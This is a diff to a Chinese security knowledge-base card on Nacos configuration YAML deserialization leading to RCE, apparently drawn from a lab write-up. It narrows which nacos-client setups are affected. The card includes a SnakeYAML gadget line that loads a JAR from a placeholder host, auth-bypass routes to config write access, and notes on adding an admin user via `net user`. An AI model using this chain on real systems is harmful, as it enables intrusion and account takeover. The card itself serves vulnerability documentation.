@@ -20,11 +20,11 @@ severity: critical
 confidence: high
 status: verified
 created: '2026-11-12'
-updated: '2026-11-12'
+updated: '2026-11-16'
 verification:
-  verified_by: verifier-V574
-  verified_at: '2026-11-12T10:57:24+08:00'
-  notes: 已对照12906原文与全部56图核对（45/46为同一张Grafana首页截图，无读取失败）：图18/19显示Nacos 1.4.1配置列表dataId=db-config/DEFAULT_GROUP；图16/17为v1 auth bypass枚举用户与创建test用户；图20 NacosRce内存马注入因sun.misc.BASE64Encoder缺失失败；图21/24/25 yaml-payload编译打包（META-INF/services/javax.script.ScriptEngineFactory）、构造方法由dig/Calculator改为net user qwq/add与localgroup administrators；图23/26 Nacos漏洞综合利用工具v4.0选择Nacos-Client Yaml反序列化模块写入dataId，内网HTTP服务收到172.30.12.6对yaml-payload.jar的GET 200；图27 RDP 172.30.12.6取flag02，证明客户端解析恶意YAML并执行命令。卡片原理（配置中心写权限+客户端SnakeYAML默认构造器解析）、利用步骤、yaml-payload代码与原文一致；原文未给受影响版本区间（Nacos 1.4.1为靶场环境版本），affected_versions已空缺符合规范。dedup：与TarzanCMS(theme.yaml上传)、Spring Actuator(bootstrap.location)、DolphinScheduler(loadAs)共用ScriptEngineManager/URLClassLoader gadget但入口、触发条件与PoC均不同，非同链；库内无其他Nacos配置YAML反序列化卡，保留合理。frontmatter无sources字段与库内既有已核验卡一致。PoC未复跑。
+  verified_by: verifier-V874
+  verified_at: '2026-11-16T21:21:01+08:00'
+  notes: 策展修订（依据文章 9803 原文）：原卡原理举例『spring-cloud-starter-alibaba-nacos-config』作为受影响客户端与原文矛盾。原文明确『该漏洞只影响单独使用 nacos-client SDK 的用户；spring cloud、springboot、dubbo 等框架并非使用 AbstractConfigChangeListener 监听配置，所以只影响使用 AbstractConfigChangeListener 监听配置的客户端』。已修正一句话结论、原理-配置即代码入口、触发条件与配置刷新表述：限定为直接使用 nacos-client SDK 且以 AbstractConfigChangeListener 监听的客户端（YmlChangeParser#doParse 路径），并注明 Spring Cloud/Dubbo/Spring Boot 不受该链影响。卡片其余内容维持 verifier-V574 对 12906 原文的核验结论；本次修订未复跑 PoC。
 url: /docs/web/java/deserialization/web-java-deser-nacos-config-yaml-snakeyaml-yaml-payload-rce/
 draft: false
 kb_aliases:
@@ -38,20 +38,20 @@ kb_aliases:
 
 ## 一句话结论
 
-当业务应用通过 Nacos 配置中心拉取并直接用 SnakeYAML 的 `new Yaml().load()` 解析某个 dataId 的 YAML 配置时，攻击者只要取得 Nacos 配置写权限（默认鉴权关闭、默认 token 密钥、认证绕过或弱口令），把 `!!javax.script.ScriptEngineManager` + `!!java.net.URLClassLoader` 的 YAML 写入该 dataId，客户端刷新/重启配置时就会远程加载攻击者 JAR 中的 ScriptEngineFactory 并执行其构造方法，形成 RCE。
+当业务应用**直接使用 nacos-client SDK 且以 `AbstractConfigChangeListener` 监听配置**（配置变更经 `YmlChangeParser` 用 SnakeYAML `new Yaml().load()` 解析某个 dataId 的 YAML）时，攻击者只要取得 Nacos 配置写权限（默认鉴权关闭、默认 token 密钥、认证绕过或弱口令），把 `!!javax.script.ScriptEngineManager` + `!!java.net.URLClassLoader` 的 YAML 写入该 dataId，客户端刷新配置时就会远程加载攻击者 JAR 中的 ScriptEngineFactory 并执行其构造方法，形成 RCE。按原文口径，该漏洞只影响此类客户端；Spring Cloud、Spring Boot、Dubbo 等框架不使用 AbstractConfigChangeListener，不受该链影响。
 
 ## 原理
 
-- **配置即代码入口**：Nacos 把配置按 `dataId + group` 存储；客户端（如 spring-cloud-starter-alibaba-nacos-config）启动或监听变更时拉取配置内容。若应用把 YAML 配置交给 `new Yaml().load(content)`（SnakeYAML 1.x 默认构造器），YAML 中的 `!!` 标签会被实例化为任意 Java 类，等价于反序列化。
+- **配置即代码入口**：Nacos 把配置按 `dataId + group` 存储；客户端监听变更时拉取配置内容。该漏洞的触发路径是客户端**直接使用 nacos-client SDK 并以 `AbstractConfigChangeListener` 注册监听**：配置变更经 ClientWorker 长轮询 → safeNotifyListener → ConfigChangeHandler.parseChangeData → `YmlChangeParser#doParse`，其中用 `new Yaml().load(content)`（SnakeYAML 1.x 默认构造器）解析，YAML 中的 `!!` 标签会被实例化为任意 Java 类，等价于反序列化。**按原文口径，该漏洞只影响单独使用 nacos-client SDK 且以 AbstractConfigChangeListener 监听配置的客户端；Spring Cloud、Spring Boot、Dubbo 等框架并非使用该监听器，因此不受该链影响。**
 - **yaml-payload 链**：`!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL ["http://host/yaml-payload.jar"]]]]` 让 SnakeYAML 构造 `ScriptEngineManager`；其构造函数通过 `ServiceLoader` 扫描 `META-INF/services/javax.script.ScriptEngineFactory`，从攻击者 JAR 载入并实例化 `AwesomeScriptEngineFactory`，构造方法/静态块中的 `Runtime.exec` 随即执行。
-- **为什么需要配置刷新**：客户端通常在启动时加载配置，并对 dataId 注册监听；写入后若应用未及时刷新，需要触发 `/actuator/refresh`、Spring Cloud 配置刷新事件或等待应用重启，payload 才会被解析。
+- **为什么需要配置刷新**：客户端通常在启动时加载配置，并对 dataId 注册监听；写入后若应用未及时刷新，需要等长轮询监听到变更或应用重启，payload 才会被解析。
 - **JAR 可达性**：目标往往不出网，因此 yaml-payload.jar 需放在目标能访问的内网主机（如已控跳板）并用 HTTP 提供；把 URL 写成该内网地址，由目标主动请求。
 - **前置权限**：Nacos 默认 `nacos.core.auth.enabled=false`、默认 token 密钥可伪造 JWT、或存在 User-Agent/末尾斜杠等认证绕过时，攻击者无需真实管理员即可创建用户或直接调用配置 API；拿到写权限后即可投毒。
 - 该链的根因是「配置中心写权限」与「客户端对配置内容做不安全反序列化」的叠加；配置中心常被当作可信基础设施，客户端对配置内容缺少类型白名单。
 
 ## 触发条件
 
-- 目标应用使用 Nacos 作为配置中心，且某个 dataId（如 `db-config`）的 YAML 内容由客户端用 SnakeYAML 默认构造器解析。
+- 目标应用**直接使用 nacos-client SDK**，并以 `AbstractConfigChangeListener` 监听该 dataId 的 YAML 配置（走 `YmlChangeParser`）；仅集成 Spring Cloud/Dubbo/Spring Boot 的客户端不使用该监听器，不在受影响范围（原文明确）。
 - 攻击者具备该 dataId 的写权限：Nacos 鉴权未开启、默认 token 密钥可伪造、存在认证绕过，或拿到管理员/弱口令。
 - 目标能访问 yaml-payload.jar 的 URL（内网 HTTP 服务即可）。
 - 配置变更能被客户端加载（监听刷新或应用重启）。
